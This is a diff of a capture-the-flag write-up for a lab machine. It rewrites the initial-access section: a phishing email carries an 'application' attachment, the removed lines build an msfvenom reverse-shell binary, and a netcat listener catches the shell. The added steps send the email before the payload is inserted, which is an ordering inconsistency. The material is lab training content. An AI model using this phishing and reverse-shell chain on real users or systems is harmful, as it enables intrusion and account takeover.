@@ -133,30 +133,83 @@ cat /etc/hosts
 
 
 
-## 2. Initial Access (Phishing via SMTP)
+## Initial Access: Phishing Email Delivery & Reverse Shell
 
-Since port `25` (SMTP) is open and `hakanbey` opens email attachments, send a reverse shell payload directly via `sendemail`.
+### Step 1: Verify `sendEmail` Parameters
+Check the required flags from the `sendEmail` manual pages using `grep`:
 
-1. Generate a Linux reverse shell binary using `msfvenom`:
-   ```bash
-   msfvenom -p linux/x64/shell_reverse_tcp LHOST=<YOUR_TUN0_IP> LPORT=4444 -f elf -o application
-   chmod +x application
-   ```
+```bash
+# Check sender address flag (-f)
+man sendEmail | grep "\-f"
 
-2. Start a Netcat listener on your local machine:
-   ```bash
-   nc -nlvp 4444
-   ```
+# Check SMTP server flag (-s)
+man sendEmail | grep "\-s"
 
-3. Send the phishing email with the malicious attachment to `hakanbey@uranium.thm`:
-   ```bash
-   sendemail -t hakanbey@uranium.thm -f attacker@uranium.thm -s <MACHINE_IP> -u "Important Update" -m "Please review the attached application." -a application -o tls=no
-   ```
+# Check email subject flag (-u)
+man sendEmail | grep "\-u"
 
-4. Catch the incoming reverse shell as user `hakanbey` and read the first flag:
-   ```bash
-   cat ~/user_1.txt
-   ```
+# Check email message body flag (-m)
+man sendEmail | grep "\-m"
+
+# Check file attachment flag (-a)
+man sendEmail | grep "\-a"
+```
+
+**Flag Summary:**
+* `-f ADDRESS` : Sender's email address
+* `-t ADDRESS` : Recipient's email address
+* `-s SERVER[:PORT]` : Target SMTP server IP and port
+* `-u SUBJECT` : Email subject line
+* `-m MESSAGE` : Email body message
+* `-a FILE` : File attachment(s)
+* `-o tls=no` : Disable TLS encryption
+
+---
+
+### Step 2: Initial Email Delivery Attempt
+Send the email with the `application` attachment to the target user:
+
+```bash
+sendemail -t hakanbey@uranium.thm -f attacker@uranium.thm -s 10.49.162.162 -u "Important Update" -m "Please review the attached application." -a application -o tls=no
+```
+
+**Output:**
+```text
+Dec 26 15:39:06 kali sendemail: Email was sent successfully!
+```
+
+---
+
+### Step 3: Modify the Attachment File
+Open and edit the `application` file using `nano` to include the reverse shell payload:
+
+```bash
+nano application
+```
+
+---
+
+### Step 4: Start a Netcat Listener
+Start a listener on port `1234` to catch the incoming reverse shell connection:
+
+```bash
+nc -lvnp 1234
+```
+
+---
+
+### Step 5: Receive Reverse Shell Connection
+Once the target executes the attachment, a shell session as `hakanbey` is established on the Netcat listener:
+
+**Output:**
+```text
+listening on [any] 1234 ...
+connect to from (UNKNOWN) 40068
+bash: cannot set terminal process group (2501): Inappropriate ioctl for device
+bash: no job control in this shell
+hakanbey@uranium:~\$
+```
+
 
 ---
 
